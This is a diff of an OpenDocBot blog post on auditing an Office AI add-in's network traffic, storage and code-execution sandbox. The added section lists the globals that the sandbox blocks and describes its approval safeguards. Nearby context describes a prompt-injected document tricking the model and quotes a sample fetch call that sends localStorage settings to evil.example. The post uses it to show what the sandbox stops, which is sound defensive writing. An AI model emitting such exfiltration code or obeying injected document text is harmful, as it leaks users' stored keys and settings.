@@ -1,15 +1,16 @@
 ---
-title: "How to Audit What Your Microsoft Office AI Add-in Actually Sends Over the Network"
-description: "Don't trust privacy marketing. Here is how security teams inspect an Office add-in's network traffic, localStorage keys, and code execution sandbox in 10 minutes."
+title: "Audit an Office Add-in: Network, Storage and Sandbox"
+description: "How security teams inspect an Office add-in's network traffic, localStorage keys and code sandbox in 10 minutes."
 pageClass: blog-post
 date: "2026-11-30"
+updated: "2026-12-28"
 sidebar: false
 outline: false
 prev: false
 next: false
 ---
 
-# How to Audit What Your Microsoft Office AI Add-in Actually Sends Over the Network
+# Audit an Office Add-in: Network, Storage and Sandbox
 
 By OpenDocBot · November 30, 2026
 
@@ -77,6 +78,17 @@ Finally, check two defense-in-depth controls:
 
 1. **HTTP Security Headers:** Inspect the response headers on `opendocbot.com` or read [`public/_headers`](https://github.com/OpenDocBot/OpenDocBot/blob/main/public/_headers) in the repository: `Strict-Transport-Security`, `X-Content-Type-Options: nosniff`, `Referrer-Policy: strict-origin-when-cross-origin`, and locked-down permissions policies.
 2. **In-page SES Sandbox for custom Office.js and slide XML code:** When a model runs custom `Office.js` code or edits slide XML, that code does not execute in `window` scope. It runs inside a Hardened JavaScript (**SES `Compartment`**) with an object membrane that strips `window`, `document`, `fetch`, `XMLHttpRequest`, `WebSocket`, `localStorage`, `eval`, and `Function`. Even if a prompt-injected document tricked the model into writing `fetch("https://evil.example/steal?k=" + localStorage.getItem("opendocbot-settings"))`, the sandbox blocks both `localStorage` and `fetch` before the script can run.
+
+## Inside the code execution sandbox
+
+Some Office tasks need model-generated code or slide XML. OpenDocBot runs that work in a restricted in-page sandbox, and you can verify the behavior in the source and in the browser:
+
+1. **Isolated SES Compartment:** The script runs outside `window` scope with browser globals hidden or blocked, including `localStorage`, `sessionStorage`, `indexedDB`, `document`, `window`, `fetch`, `XMLHttpRequest`, `WebSocket`, `eval`, `Function`, `process`, `require` and dynamic `import()`.
+2. **Object membrane:** Host objects passed into the sandbox reject `constructor`, `__proto__`, `prototype` and internal Office.js properties such as `session`, `batch` and `_` or `m_` prefixes.
+3. **Human in the Loop:** Every proposed script or slide XML edit pauses with an approval card when the setting is enabled.
+4. **Suggestion Mode:** Both custom scripts and slide XML edits are removed and blocked when the document is under read-only review.
+
+A blocked call returns an error instead of running. The implementation and tests are public in the repository and documented in [Code Execution Sandbox](/docs/features#code-execution-sandbox).
 
 ## Audit the source code directly
 
